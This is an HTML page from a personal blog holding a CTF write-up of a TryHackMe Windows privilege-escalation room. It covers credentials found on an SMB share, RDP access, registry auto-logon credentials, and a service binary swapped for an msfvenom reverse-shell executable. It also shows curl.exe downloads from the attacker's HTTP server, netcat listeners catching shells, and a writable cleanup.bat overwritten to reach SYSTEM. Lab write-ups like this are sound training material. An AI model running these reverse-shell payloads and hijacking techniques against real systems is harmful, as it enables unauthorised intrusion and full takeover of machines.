@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Windows Jump CTF writeup | Ajay</title>
+<meta name="description" content="Writeup of the Windows Jump room on TryHackMe: from credentials on a public SMB share to SYSTEM.">
+<meta property="og:title" content="Windows Jump CTF writeup | Ajay">
+<meta property="og:description" content="Writeup of the Windows Jump room on TryHackMe: from credentials on a public SMB share to SYSTEM.">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://ajaycarsan.me/writeups/windows-jump.html">
+<meta property="og:image" content="https://ajaycarsan.me/assets/img/share.png">
+<link rel="canonical" href="https://ajaycarsan.me/writeups/windows-jump.html">
+<meta name="theme-color" content="#eceefa">
+<link rel="icon" href="../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../css/style.css">
+<script>
+/* Same motion setting as the homepage. */
+(() => {
+  let on = false;
+  try { on = localStorage.getItem("motion") === "on"; } catch (e) {}
+  document.documentElement.classList.toggle("calm", matchMedia("(prefers-reduced-motion: reduce)").matches && !on);
+})();
+</script>
+</head>
+<body class="page">
+<nav aria-label="Main">
+  <a href="../index.html">Home</a>
+  <a href="../ctf-writeups.html">CTF Writeups</a>
+</nav>
+
+<main>
+  <h1>Windows Jump</h1>
+  <dl class="facts">
+    <div><dt>Platform</dt><dd>TryHackMe</dd></div>
+    <div><dt>Difficulty</dt><dd>Medium</dd></div>
+    <div><dt>Date</dt><dd>29 December 2026</dd></div>
+    <div><dt>Target IP</dt><dd>Varied</dd></div>
+  </dl>
+
+  <article class="article">
+<h2>Recon</h2>
+<pre tabindex="0"><code>┌──(kali㉿kali)-[~]
+└─$ nmap -sS -sV 10.48.173.24
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-29 08:45 -0500
+Note: Host seems down. If it is really up, but blocking our ping probes, try -Pn
+Nmap done: 1 IP address (0 hosts up) scanned in 3.39 seconds</code></pre>
+
+<h2>Enumeration</h2>
+<p>What I found:</p>
+<ul>
+  <li>Stray file on a public SMB share</li>
+</ul>
+<pre tabindex="0"><code>┌──(kali㉿kali)-[~]
+└─$ cat welcome.txt
+Welcome to CORP-NET.
+
+New employee default credentials
+================================
+Username : thmuser
+Password : Password1!
+
+Please change your password after first login.</code></pre>
+
+<h2>Initial access</h2>
+<p>How I got in:</p>
+<p>Used Remmina, which is an RDP client, to have a fully interactive session with the exposed credentials.</p>
+<figure>
+  <a href="../assets/img/writeups/windows-jump-remmina.png"><img src="../assets/img/writeups/windows-jump-remmina.png" alt="Remmina connected to the target's Windows desktop, with a Command Prompt listing scheduled tasks, including CreateObjectTask" loading="lazy" width="1915" height="971"></a>
+</figure>
+
+<h2>Privilege escalation</h2>
+<p>Interesting tasks from schtasks:</p>
+<ul>
+  <li>CreateObjectTask</li>
+  <li>RefreshCache</li>
+  <li>Device</li>
+</ul>
+<p>I referred to the write-up because I tried almost everything I learnt inside the Windows Privilege Escalation room *.</p>
+<p>The following command was taken from the writeup:</p>
+<pre tabindex="0"><code># Queries the configurations for an auto-logon user
+&gt; reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"</code></pre>
+<p>Then run cmd.exe as notadmin</p>
+<pre tabindex="0"><code>&gt; runas /user:notadmin cmd.exe
+&gt; Enter the password for notadmin: P@ssw0rd!</code></pre>
+<p>Again the command that I needed to use was partially not taught in the Windows Privilege Escalation room.</p>
+<pre tabindex="0"><code>&gt; wmic get service name,startname,pathname | findstr /i "svcadmin"</code></pre>
+<p>Searching for svcadmin is crucial because that is the next user that we are trying to escalate to. In the practice room I only thought wmic was used to get product as with the following command:</p>
+<pre tabindex="0"><code>&gt; wmic get product name,version,vendor</code></pre>
+<p>I discovered the file:</p>
+<pre tabindex="0"><code>&gt; C:\Windows\THMSVC\svc.exe</code></pre>
+<p>Then I created the malicious file using msfvenom:</p>
+<pre tabindex="0"><code>$ msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.155.139 LPORT=5555 -f exe-service -o svc.exe
+
+$ python -m http.server 8080</code></pre>
+<p>This is where I gave up for 29/12/2026, because when I requested the file from my python server using curl.exe the system said that I had insufficient permissions even though I double checked multiple times using:</p>
+<pre tabindex="0"><code>&gt; icacls C:\Windows\THMSVC
+&gt; icacls C:\Windows\THMSVC\svc.exe</code></pre>
+<p>This showed that I had (F) permissions or full permissions over the file and folder. Even so the file could not get saved due to "insufficient permissions"</p>
+<h3>30/12/2026</h3>
+<p>Today I did the exact same steps and was able to write to folder \THMSVC so yesterday it must've been a bad configuration or some other unknown problem.</p>
+<pre tabindex="0"><code>C:\Windows\THMSVC&gt;curl.exe -O http://192.168.155.139:8080/svc.exe
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100 12288  100 12288    0     0  12288      0  0:00:01 --:--:--  0:00:01  190k</code></pre>
+<pre tabindex="0"><code>┌──(kali㉿kali)-[~]
+└─$ nc -lvnp 5555
+listening on [any] 5555 ...
+connect to [192.168.155.139] from (UNKNOWN) [10.48.152.211] 49760
+Microsoft Windows [Version 10.0.17763.1821]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32&gt;</code></pre>
+<pre tabindex="0"><code>C:\Users\svcadmin\Desktop&gt;type flag3.txt
+type flag3.txt
+THM{redacted}</code></pre>
+<p>As svcadmin:</p>
+<ul>
+  <li>Check services using "sc"</li>
+  <li>Check privileges using "whoami /priv"</li>
+  <li>Check schtasks</li>
+  <li>Check cmdkey /list</li>
+</ul>
+<p>I checked the above things as svcadmin but nothing turned up</p>
+<p>How I got root or SYSTEM:</p>
+<pre tabindex="0"><code># Nothing was appearing in schtasks, checked the writeup and saw they checked under C:\Windows\Tasks
+&gt; cd C:\Windows\Tasks
+ Directory of C:\Windows\Tasks
+
+12/30/2026  05:02 AM    &lt;DIR&gt;          .
+12/30/2026  05:02 AM    &lt;DIR&gt;          ..
+12/30/2026  05:07 AM                29 cleanup.bat</code></pre>
+<p>Check icacls:</p>
+<pre tabindex="0"><code>&gt; icacls cleanup.bat
+cleanup.bat BUILTIN\Users:(I)(RX)
+            PRIVESC\svcadmin:(I)(M)
+            BUILTIN\Administrators:(I)(F)
+            NT AUTHORITY\SYSTEM:(I)(F)</code></pre>
+<p>It shows that the svcadmin account (which we are) has modify privileges</p>
+<pre tabindex="0"><code>$ msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.155.139 LPORT=4444 -f exe -o shell.exe</code></pre>
+<pre tabindex="0"><code>&gt; curl.exe -O http://192.168.155.139:8080/shell.exe
+# Points the cleanup.bat file to our malicious file
+&gt; cmd /c "echo C:\Windows\Tasks\shell.exe &gt; C:\Windows\Tasks\cleanup.bat"</code></pre>
+<pre tabindex="0"><code>┌──(kali㉿kali)-[~]
+└─$ nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [192.168.155.139] from (UNKNOWN) [10.49.174.67] 49919
+Microsoft Windows [Version 10.0.17763.1821]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32&gt;cd ../../
+cd ../../
+
+C:\&gt;dir
+dir
+ Volume in drive C has no label.
+ Volume Serial Number is A8A4-C362
+
+ Directory of C:\
+
+11/14/2018  06:56 AM    &lt;DIR&gt;          EFI
+05/11/2026  06:42 AM                25 flag4.txt
+05/13/2020  05:58 PM    &lt;DIR&gt;          PerfLogs
+11/14/2018  04:10 PM    &lt;DIR&gt;          Program Files
+03/11/2021  07:29 AM    &lt;DIR&gt;          Program Files (x86)
+05/11/2026  06:40 AM    &lt;DIR&gt;          share
+12/30/2026  04:54 AM    &lt;DIR&gt;          Users
+05/11/2026  06:41 AM    &lt;DIR&gt;          Windows
+               1 File(s)             25 bytes
+               7 Dir(s)  14,608,584,704 bytes free
+
+C:\&gt;type flag4.txt
+type flag4.txt
+THM{redacted}</code></pre>
+
+<h2>What I tried that failed</h2>
+<ul>
+  <li>I tried a lot of different things, including a lot of things from the Windows Privilege Escalation room</li>
+  <li>One thing I really was looking for was misconfigured privileges by checking whoami /priv but no misconfigurations were present</li>
+</ul>
+
+<h2>What I learned</h2>
+<ul>
+  <li>A lot of the commands and techniques shown in the learning room before this CTF challenge just needed to be applied in a different way to be able to reach certain flags</li>
+  <li>Many of the solutions were easy</li>
+  <li>I need to implement a "hacker" brain to be able to apply what I know to different situations. For example I kept checking the "schtasks" command even though nothing showed up when I should've checked "C:\Windows\Tasks"</li>
+</ul>
+<p>*The TryHackMe room that was supposed to prepare for this CTF challenge never mentioned the auto-logon place so that is why I had to use the writeup command</p>
+  </article>
+  <p class="back"><a href="../ctf-writeups.html">All CTF writeups</a></p>
+</main>
+</body>
+</html>
